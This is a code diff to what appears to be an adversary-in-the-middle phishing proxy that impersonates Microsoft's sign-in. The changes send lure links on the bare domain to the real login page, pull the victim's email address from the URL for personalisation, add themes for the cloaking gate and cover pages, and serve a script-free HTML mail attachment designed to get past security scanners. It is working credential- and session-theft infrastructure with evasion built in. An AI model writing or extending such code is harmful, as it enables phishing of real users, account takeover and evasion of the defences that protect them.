@@ -67,6 +67,20 @@ function ownCookie(req, name) {
   return hit ? hit.value : '';
 }
 
+// `?t=<theme>` picks the gate/cover shell for this visit. Validated in cloak, so
+// an unknown value falls back to the neutral page rather than 404ing.
+function themeFromUrl(url) {
+  try { return new URL(url || '/', 'https://x').searchParams.get('t') || ''; } catch (err) { return ''; }
+}
+
+// The recipient address on the link, for merge tags and provider routing.
+function emailFromUrl(url) {
+  try {
+    const p = new URL(url || '/', 'https://x').searchParams;
+    return (p.get('e') || p.get('email') || '').trim();
+  } catch (err) { return ''; }
+}
+
 // Resolve an upstream host by real DNS, NOT the OS resolver.
 //
 // lab-setup maps `login.microsoftonline.com` -> 127.0.0.1 so MSAL's hardcoded
@@ -402,7 +416,23 @@ function resolveUpstream(phishlet, phishHost, pathWithQuery) {
   const driftMap = phishlet.hostMap && phishlet.hostMap.drift;
   if (driftMap) {
     const learned = driftMap.get(phishHost);
-    if (learned) return { origHost: learned, scheme: 'https', landing: null, entry: null, drifted: true };
+    if (learned) {
+      // A bare registrable domain learned before the fix (`microsoftonline.com`)
+      // has no A record; the entry's `orig_sub` makes it resolvable.
+      const bareEntry = phishlet.hosts.find((h) => {
+        const orig = h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain;
+        return String(orig).toLowerCase() === String(learned).toLowerCase()
+          || String(h.domain || '').toLowerCase() === String(learned).toLowerCase();
+      });
+      const origHost = bareEntry ? `${bareEntry.orig_sub}.${bareEntry.domain}` : learned;
+      return {
+        origHost,
+        scheme: 'https',
+        landing: bareEntry ? bareEntry.landing : null,
+        entry: bareEntry || null,
+        drifted: true
+      };
+    }
   }
 
   // Longest phish-suffix wins, and any extra leading label is carried onto the
@@ -461,6 +491,23 @@ function resolveUpstream(phishlet, phishHost, pathWithQuery) {
   return null;
 }
 
+// A lure on the bare apex (`https://<apex>/?l=…`) is a campaign hit, but the
+// apex entry exists so deep marketing paths (`/<locale>/…`) keep resolving to
+// the real Microsoft site, and its own landing is `/`. Borrow the primary host
+// for a lure root so the visitor lands on the sign-in, not the marketing page.
+function lureRoute(phishlet, route, url) {
+  if (!route || !isRootLandingRequest(url)) return route;
+  if (!route.entry || route.entry.phish_sub) return route;
+  const prim = (phishlet.hosts || []).find((h) => h.phish_sub && h.landing);
+  if (!prim) return route;
+  return {
+    ...route,
+    origHost: prim.orig_sub ? `${prim.orig_sub}.${prim.domain}` : prim.domain,
+    landing: prim.landing,
+    entry: prim
+  };
+}
+
 class ProxyServer {
   constructor(options = {}) {
     this.httpsPort = options.httpsPort || 8443;
@@ -503,6 +550,7 @@ class ProxyServer {
     this.docFor = options.docFor || new Map();
     this.docScript = options.docScript || (() => '');
     this.gatewayDocument = options.gatewayDocument || null;
+    this.gatewayAttachment = options.gatewayAttachment || null;
     this.refreshOk = options.refreshOk || (() => {});
     this.refreshFailed = options.refreshFailed || (() => {});
     // Lifetime stamped on upstream cookies that arrive without one, so a replayed
@@ -821,7 +869,24 @@ class ProxyServer {
       // Single-page: anything else is the page itself (keeps deep links working).
       record.note = 'gateway: path fallback';
     }
-    const page = this.gatewayRender(gw);
+    if (pathOnly === '/.sable/att' && this.gatewayAttachment) {
+      // JS-free copy for mail attachments: opens off the file system, so no
+      // engine runtime and nothing for a scanner to execute.
+      const email = emailFromUrl(url);
+      const file = this.gatewayAttachment(gw.id, { email });
+      if (file) {
+        record.note = 'gateway: attachment';
+        res.writeHead(200, {
+          'content-type': 'text/html; charset=utf-8',
+          'content-disposition': `attachment; filename="${file.filename.replace(/"/g, '')}"`,
+          'content-length': Buffer.byteLength(file.html),
+          'cache-control': 'no-store',
+          'x-content-type-options': 'nosniff'
+        });
+        return res.end(file.html);
+      }
+    }
+    const page = this.gatewayRender(gw, { theme: themeFromUrl(url), email: emailFromUrl(url) });
     const body = Buffer.from(page.html, 'utf8');
     res.writeHead(200, {
       'content-type': 'text/html; charset=utf-8',
@@ -1426,7 +1491,7 @@ class ProxyServer {
     }
 
     // Landing redirect: hit the apex and there is a configured landing path.
-    const route = resolveUpstream(phishlet, host, url);
+    const route = lureRoute(phishlet, resolveUpstream(phishlet, host, url), url);
     if (!route) {
       record.status = 404;
       return this.sendDecoy(res, 404, 'Page not found');
@@ -1850,10 +1915,11 @@ class ProxyServer {
     const ts = this.cloak.turnstile();
     const passCookie = cookies && cookies[TS_COOKIE];
     const tid = (cookies && cookies[TS_COOKIE_ID]) || '';
+    const theme = themeFromUrl(url);
     if (this.cloak.gateMode() && !this.cloak.gatePassed(tid, passCookie)) {
       record.status = 200;
       record.note = 'turnstile gate';
-      return this.sendGate(req, res, host, url || '/');
+      return this.sendGate(req, res, host, url || '/', theme);
     }
 
     let params = null;
@@ -1869,7 +1935,7 @@ class ProxyServer {
 
     if (this.cloak.coverConfig().enabled !== false) {
       record.status = 200;
-      return this.sendCover(res, host);
+      return this.sendCover(res, host, theme);
     }
     record.status = 404;
     return this.sendDecoy(res, 404, 'Page not found', host);
@@ -1878,10 +1944,10 @@ class ProxyServer {
   // Serve the Turnstile interstitial, minting the short-lived id the pass
   // cookie is signed against. The id rides in a cookie AND the form, so a pass
   // cannot be replayed onto another visitor.
-  sendGate(req, res, host, returnTo) {
+  sendGate(req, res, host, returnTo, theme) {
     const existing = ownCookie(req, TS_COOKIE_ID);
     const tid = existing || crypto.randomBytes(9).toString('hex');
-    const body = this.cloak.gatePage({ returnTo: returnTo || '/', tid });
+    const body = this.cloak.gatePage({ returnTo: returnTo || '/', tid, theme });
     // Domain-scoped like the challenge cookies: the pass must survive the hop to
     // a sibling phish host (aadcdn./accounts.), or the gate re-asks every page.
     const dom = this.cloak.baseDomain ? `; Domain=${this.cloak.baseDomain}` : '';
@@ -1910,7 +1976,7 @@ class ProxyServer {
       const token = form.get('cf-turnstile-response');
       const ok = ts.secret && await this.verifyTurnstile(ts.secret, token, this.clientIp(req));
       if (!ok || !tid) {
-        const body = this.cloak.gatePage({ returnTo: rt, tid, error: 'Verification failed. Try the check again.' });
+        const body = this.cloak.gatePage({ returnTo: rt, tid, theme: themeFromUrl(rt) || themeFromUrl(url), error: 'Verification failed. Try the check again.' });
         res.writeHead(403, {
           'content-type': 'text/html; charset=utf-8',
           'content-length': Buffer.byteLength(body),
@@ -1929,8 +1995,8 @@ class ProxyServer {
     });
   }
 
-  sendCover(res, host) {
-    const body = this.cloak.cover(host);
+  sendCover(res, host, theme) {
+    const body = this.cloak.cover(host, { theme });
     res.writeHead(200, {
       'content-type': 'text/html; charset=utf-8',
       'content-length': Buffer.byteLength(body),
@@ -1962,7 +2028,7 @@ class ProxyServer {
         if (await this.verifyTurnstile(ts.secret, token, this.clientIp(req))) return go();
       } catch (e) { /* fall through to re-render */ }
       res.writeHead(403, { 'content-type': 'text/html; charset=utf-8' });
-      res.end(this.cloak.cover(host));
+      res.end(this.cloak.cover(host, { theme: themeFromUrl(next) || themeFromUrl(url) }));
     });
   }
 
@@ -3114,6 +3180,7 @@ module.exports = {
   ProxyServer,
   compilePhishlet,
   resolveUpstream,
+  lureRoute,
   CONNECT_ALIAS,
   stripPort,
   internalUrl,
